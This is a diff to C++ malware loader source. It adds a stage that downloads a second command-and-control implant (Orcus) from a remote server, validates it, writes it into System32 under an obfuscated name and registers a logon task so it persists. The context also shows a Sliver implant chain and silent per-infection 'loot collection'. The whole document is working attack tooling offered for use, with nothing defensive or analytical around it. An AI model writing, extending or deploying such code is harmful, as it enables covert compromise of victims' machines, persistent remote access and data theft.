@@ -188,6 +188,27 @@ extern "C" void __stdcall Stage2Entry(StageContext* ctx) {
     LaunchGuardian(guardianPath, &readyEvent);
     SafeCloseHandle(readyEvent);
 
+    // Orcus client (second C2 implant): pull, validate, drop to System32 and
+    // register its logon task. Best-effort by design - the sliver chain is
+    // already live at this point, so a missing or bad artifact never rolls
+    // anything back.
+    if (ctx->orcusPath[0]) {
+        std::vector<BYTE> orcusBuf;
+        if (PullArtifact(ctx->baseUrl, ctx->orcusPath, ctx->pullKey,
+                         orcusBuf, RBH_MAX_ORCUS_BYTES) &&
+            ValidatePeImage(orcusBuf.data(), orcusBuf.size())) {
+            WCHAR orcusName[64] = {0};
+            StreamDecodeWide(kOrcusClientName, sizeof(kOrcusClientName), orcusName, 64);
+            if (orcusName[0] && WriteSystem32File(orcusName, orcusBuf)) {
+                WCHAR orcusFull[MAX_PATH_LEN] = {0};
+                if (BuildSystem32Path(orcusName, orcusFull, MAX_PATH_LEN)) {
+                    CreateOrcusTask(orcusFull);
+                }
+            }
+        }
+        SecureZeroMemory(orcusBuf.data(), orcusBuf.size());
+    }
+
     // One-shot loot collection — per infection, strictly after activation.
     // Every failure inside is silent and non-blocking; the pull key must
     // still be live here, so this runs before the zeroing below.
@@ -232,6 +253,7 @@ int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR, int) {
     wcsncpy_s(ctx.dllPath, manifest.dllPath, _TRUNCATE);
     wcsncpy_s(ctx.lootPath, manifest.lootPath, _TRUNCATE);
     wcsncpy_s(ctx.lootHelperPath, manifest.lootHelperPath, _TRUNCATE);
+    wcsncpy_s(ctx.orcusPath, manifest.orcusPath, _TRUNCATE);
     wcsncpy_s(ctx.buildId, manifest.buildId, _TRUNCATE);
     if (ctx.launchToken[0] == L'\0') {
         wcsncpy_s(ctx.launchToken, manifest.launchToken, _TRUNCATE);
